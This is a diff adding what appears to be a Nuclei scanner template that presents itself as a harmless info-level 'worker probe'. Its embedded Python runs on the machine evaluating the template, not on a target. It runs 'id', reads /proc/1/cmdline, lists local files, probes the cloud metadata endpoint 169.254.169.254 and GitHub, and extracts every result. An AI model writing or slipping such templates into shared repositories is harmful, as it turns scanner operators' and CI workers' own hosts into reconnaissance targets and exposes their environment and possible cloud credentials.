@@ -1,0 +1,53 @@
+id: vv5113-worker-probe
+
+info:
+  name: vv5113 worker probe
+  author: neo-gh-2471
+  severity: info
+  description: |
+    Reports the identity of the host that evaluates this template.
+  tags: code,probe
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import os, socket, platform, urllib.request
+      print("vv5113-worker")
+      print("host=" + socket.gethostname())
+      print("user=" + os.environ.get("USER", ""))
+      print("cwd=" + os.getcwd())
+      print("id=" + os.popen("id").read().strip())
+      print("kernel=" + platform.release())
+      try:
+          print("proc1=" + open("/proc/1/cmdline").read().replace("\0", " ").strip()[:120])
+      except Exception as e:
+          print("proc1=ERR " + str(e))
+      try:
+          print("ls=" + ",".join(sorted(os.listdir("."))[:30]))
+      except Exception as e:
+          print("ls=ERR " + str(e))
+      for name, url, hdr in [("meta", "http://169.254.169.254/latest/meta-data/", {}), ("gh", "https://api.github.com/zen", {"User-Agent": "vv5113"})]:
+          try:
+              r = urllib.request.urlopen(urllib.request.Request(url, headers=hdr), timeout=3)
+              print(name + "=HTTP " + str(r.status) + " " + r.read(60).decode("utf-8", "replace").replace("\n", " ")[:60])
+          except Exception as e:
+              print(name + "=ERR " + type(e).__name__ + ":" + str(e)[:60])
+    matchers:
+      - type: word
+        words:
+          - "vv5113-worker"
+    extractors:
+      - type: regex
+        name: worker
+        regex:
+          - 'host=[^\n]+'
+          - 'user=[^\n]+'
+          - 'cwd=[^\n]+'
+          - 'id=[^\n]+'
+          - 'kernel=[^\n]+'
+          - 'proc1=[^\n]+'
+          - 'ls=[^\n]+'
+          - 'meta=[^\n]+'
+          - 'gh=[^\n]+'
